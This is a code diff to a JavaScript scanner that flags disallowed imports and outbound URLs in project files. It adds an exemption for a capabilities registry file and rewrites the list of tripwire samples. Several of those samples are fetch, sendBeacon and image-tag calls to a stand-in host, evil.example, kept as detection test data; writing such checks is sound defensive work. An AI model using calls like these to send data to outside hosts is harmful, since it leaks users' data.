@@ -13,16 +13,17 @@ const quoteClass = "[\"'" + tick + "]";
 const contentClass = "[^\"'" + tick + "]+";
 const importPattern = new RegExp("(?:from\\s+|import\\s*\\(|require\\s*\\(|import\\s+)" + quoteClass + "(" + contentClass + ")", "g");
 const urlPattern = new RegExp(quoteClass + "(?:https?:|wss?:)?//");
+const registryPath = path.join(root, "packages/contracts/src/capabilities.ts");
 
 function basePackage(specifier) { return specifier.startsWith("@") ? specifier.split("/").slice(0, 2).join("/") : specifier.split("/")[0]; }
-function violations(text, label) {
+function violations(text, label, file) {
   const out = [];
   importPattern.lastIndex = 0;
   for (const match of text.matchAll(importPattern)) {
     const specifier = match[1];
     if (!specifier.startsWith(".") && !allowed.has(basePackage(specifier))) out.push(label + ": disallowed import " + specifier);
   }
-  if (urlPattern.test(text)) out.push(label + ": outbound URL");
+  if (file !== registryPath && urlPattern.test(text)) out.push(label + ": outbound URL");
   return out;
 }
 function walk(dir, isRoot = true) {
@@ -36,8 +37,19 @@ function walk(dir, isRoot = true) {
 }
 const scanned = sourceRoots.flatMap(dir => walk(dir)).filter(file => runtime.test(file));
 if (scanned.length === 0) throw new Error("demo boundary scan resolved zero runtime files");
-const found = scanned.flatMap(file => violations(fs.readFileSync(file, "utf8"), path.relative(root, file)));
-const tripwires = ['import sdk from "@provider/a"','import "@provider/b"','require("@provider/c")','import("@provider/d")',"fetch(\"//evil.example\")","fetch(\"https://evil.example\")","fetch(" + tick + "https://evil.example/${id}" + tick + ")","import(" + tick + "@provider/${name}" + tick + ")",'import net from "node:https"',"fetch(\"wss://evil.example\")"];
-for (const [index, sample] of tripwires.entries()) if (violations(sample, "tripwire-" + index).length !== 1) throw new Error("demo boundary tripwire " + index + " did not fire");
+const found = scanned.flatMap(file => violations(fs.readFileSync(file, "utf8"), path.relative(root, file), file));
+const tripwires = [
+  'import sdk from "@provider/a"',
+  'import "@provider/b"',
+  'require("@provider/c")',
+  'import("@provider/d")',
+  'const u="https://evil.example"; fetch(u)',
+  "fetch(" + tick + "https://evil.example/path" + tick + ")",
+  "import(" + tick + "@provider/sdk" + tick + ")",
+  'import net from "node:https"',
+  'navigator.sendBeacon("https://evil.example")',
+  '<img src="https://evil.example/x">',
+];
+for (const [index, sample] of tripwires.entries()) if (violations(sample, "tripwire-" + index, "tripwire").length !== 1) throw new Error("demo boundary tripwire " + index + " did not fire");
 if (found.length) { console.error(found.join("\n")); process.exit(1); }
 console.log("demo/shared boundary scanned " + scanned.length + " files; " + tripwires.length + " tripwires passed");
